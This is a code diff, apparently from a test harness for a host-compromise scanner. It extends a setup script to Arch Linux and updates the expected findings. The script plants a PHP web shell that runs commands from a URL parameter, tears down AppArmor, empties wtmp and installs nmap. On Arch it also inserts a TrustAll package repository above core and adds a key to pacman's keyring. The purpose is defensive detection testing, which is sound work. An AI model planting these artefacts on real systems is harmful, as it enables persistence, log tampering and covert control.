@@ -131,8 +131,9 @@ printf '%s\n' '<?php echo shell_exec($_GET["c"] ?? "id"); ?>' > "$root/cc-shell.
     || fail webshell
 # Owned by the web account, as a file a web shell writes is: the chain
 # follows that account from the script to what it starts.
-chown "$(id -u apache >/dev/null 2>&1 && echo apache || echo www-data)" "$root/cc-shell.php" \
-    || fail webshell-owner
+# PHP-FPM's: Rocky's apache, Arch's http, Ubuntu's www-data (made above on the others too).
+for owner in apache http www-data; do id -u "$owner" >/dev/null 2>&1 && break; done
+chown "$owner" "$root/cc-shell.php" || fail webshell-owner
 for c in id 'uname%20-a' 'sh%20-c%20id'; do
     curl -s -o /dev/null "http://127.0.0.1/cc-shell.php?c=$c" || fail webshell-request
 done
@@ -156,9 +157,9 @@ elif command -v aa-teardown >/dev/null 2>&1; then
     aa-teardown >/dev/null 2>&1
     after=$(wc -l < /sys/kernel/security/apparmor/profiles)
     [ "$after" -lt "$before" ] || fail apparmor
-else
+elif ! command -v pacman >/dev/null 2>&1; then
     fail mac-unavailable
-fi
+fi  # Arch: neither, out of the box, so nothing to turn down
 # The login records emptied.
 : > /var/log/wtmp || fail wtmp
 # --- Software (2.6) ---
@@ -168,8 +169,10 @@ if command -v apt-get >/dev/null 2>&1; then
     export DEBIAN_FRONTEND=noninteractive
     apt-get -o DPkg::Lock::Timeout=600 update -qq >/dev/null 2>&1
     apt-get -o DPkg::Lock::Timeout=600 install -y -qq nmap >/dev/null 2>&1 || fail nmap
-else
+elif command -v dnf >/dev/null 2>&1; then
     dnf install -y -q nmap >/dev/null 2>&1 || fail nmap
+else
+    pacman -S --noconfirm --needed nmap >/dev/null 2>&1 || fail nmap
 fi
 # A package repository with its own signing key (disabled: nothing is fetched).
 if [ -d /etc/apt/sources.list.d ]; then
@@ -177,6 +180,21 @@ if [ -d /etc/apt/sources.list.d ]; then
     head -c 512 /dev/urandom > /etc/apt/keyrings/cc-proof.gpg
     echo 'deb [signed-by=/etc/apt/keyrings/cc-proof.gpg] https://example.invalid/ stable main' \
         > /etc/apt/sources.list.d/cc-proof.list || fail repository
+elif [ -f /etc/pacman.conf ]; then
+    # Arch: a repository above the first one (core on Arch, omarchy on Omarchy), taking its
+    # packages over, and a key of its own in pacman's keyring. Nothing is fetched: nothing runs
+    # pacman after this.
+    repo='[cc-proof]\nSigLevel = Optional TrustAll\nServer = https://example.invalid/$arch\n'
+    first=$(grep -o '^\[[^]]*\]$' /etc/pacman.conf | grep -vx '\[options\]' | head -1)
+    sed -i "0,/^\\$first\$/s||$repo\n$first|" /etc/pacman.conf
+    grep -q '^\[cc-proof\]$' /etc/pacman.conf || fail repository
+    g=$(mktemp -d)
+    { gpg --batch -q --homedir "$g" --passphrase '' \
+          --quick-gen-key 'cc proof <cc-proof@example.invalid>' ed25519 sign never \
+      && gpg --batch -q --homedir "$g" --armor --export > "$g/cc-proof.asc" \
+      && pacman-key --add "$g/cc-proof.asc"; } >/dev/null 2>&1 || fail key
+    gpgconf --homedir "$g" --kill gpg-agent 2>/dev/null || true
+    rm -rf "$g"
 else
     head -c 512 /dev/urandom > /etc/pki/rpm-gpg/RPM-GPG-KEY-cc-proof
     printf '%s\n' '[cc-proof]' 'name=cc proof' 'baseurl=https://example.invalid/' 'enabled=0' \
@@ -232,6 +250,28 @@ server {
 }
 SITE
 fi
+if command -v pacman >/dev/null 2>&1; then
+    # Arch's nginx serves /usr/share/nginx/html and doesn't pass PHP on: it does here, to
+    # PHP-FPM's socket, as its web account (http), with the access log where nginx keeps it.
+    cat > /etc/nginx/nginx.conf <<'CONF'
+user http;
+worker_processes 1;
+events { worker_connections 1024; }
+http {
+    include mime.types;
+    access_log /var/log/nginx/access.log;
+    server {
+        listen 80 default_server;
+        root /usr/share/nginx/html;
+        index index.html index.php;
+        location ~ \.php$ {
+            include fastcgi.conf;
+            fastcgi_pass unix:/run/php-fpm/php-fpm.sock;
+        }
+    }
+}
+CONF
+fi
 systemctl reload nginx
 """
 
@@ -245,8 +285,9 @@ class Expected:
     title: str = ""  # and this in its title, where the check has several rules
 
 
-def expectations(root_fingerprint: str) -> list[Expected]:
-    return [
+def expectations(root_fingerprint: str, distro: str = "ubuntu24.04") -> list[Expected]:
+    arch = distro in ("arch", "omarchy")  # Omarchy is Arch underneath (plan A.6)
+    found = [
         Expected("a second UID 0 account", "account.uid0", "cc-toor", "high"),
         # Root's own finding: on the RHEL family the operator account's home is /root too, so
         # the same key is reported for operator as well, and a fingerprint alone would match it.
@@ -302,13 +343,23 @@ def expectations(root_fingerprint: str) -> list[Expected]:
             "/dev/null",
         ),
         Expected("auditd stopped", "logs.stopped", "", "high"),
-        Expected("SELinux or AppArmor turned down", "mac.disabled", "", "high"),
         Expected("the login records emptied", "logs.cleared", "/var/log/wtmp", "high"),
         Expected("an attack tool installed", "software.tools", "nmap", "medium"),
+        # Arch's goes above core: pacman then takes its packages from it first.
         Expected(
-            "a package repository added", "software.repository", "cc-proof", "medium", "repository"
+            "a package repository added",
+            "software.repository",
+            "cc-proof",
+            "high" if arch else "medium",
+            "above others" if arch else "repository",
         ),
-        Expected("a signing key added", "software.repository", "cc-proof", "medium", "key"),
+        Expected(
+            "a signing key added",
+            "software.repository",
+            "/etc/pacman.d/gnupg/" if arch else "cc-proof",  # pacman's keyring is one file
+            "medium",
+            "key",
+        ),
         Expected("mail from the web-server account", "mail.web_user", "www-data", "medium"),
         Expected("a burst of outgoing mail", "mail.volume", "deliveries attempted", "medium"),
         Expected("mail to many new domains", "mail.domains", "new domains", "medium"),
@@ -327,6 +378,9 @@ def expectations(root_fingerprint: str) -> list[Expected]:
             "traversal attack answered",
         ),
     ]
+    if not arch:  # Arch has neither SELinux nor AppArmor out of the box
+        found.append(Expected("SELinux or AppArmor turned down", "mac.disabled", "", "high"))
+    return found
 
 
 # Chains the behaviours must complete (the correlation bonus applies).
@@ -435,10 +489,12 @@ async def detect(
             config=None,
         ) as conn:
             controller = (await conn.run("echo $SSH_CLIENT", check=True, timeout=60)).stdout
-            setup = proof.SETUP.replace("{controller}", controller.split()[0]).replace(
-                "{scanner_key}", scanner_key.export_public_key().decode().strip()
+            setup = proof.setup_script(
+                distro,
+                controller.split()[0],
+                scanner_key.export_public_key().decode().strip(),
             )
-            await proof.set_up(conn, setup, distro)
+            await proof.set_up(conn, setup, distro, proof.setup_timeout(distro))
             await conn.run(WEB_SETUP, check=True, timeout=120)
             home = work / f"{distro}-home"
             # Access logs too: the web checks read them (policy §7's opt-in).
@@ -501,6 +557,7 @@ async def detect(
                         name,
                         [p for p in protect if p],
                         golden_dir,
+                        label=f"{distro}-proof" if distro in ("arch", "omarchy") else None,
                     )
                     print(f"{distro}: golden case {path}")
         finally:
@@ -508,7 +565,7 @@ async def detect(
         failed = [c for c in assessment["checks"] if c["status"].startswith("failed")]
         result.missing += [f"check {c['check']} {c['status']}" for c in failed]
         found, missing, other = judge(
-            assessment["findings"], expectations(backdoor.get_fingerprint("sha256"))
+            assessment["findings"], expectations(backdoor.get_fingerprint("sha256"), distro)
         )
         result.found, result.other = found, other
         result.missing += missing
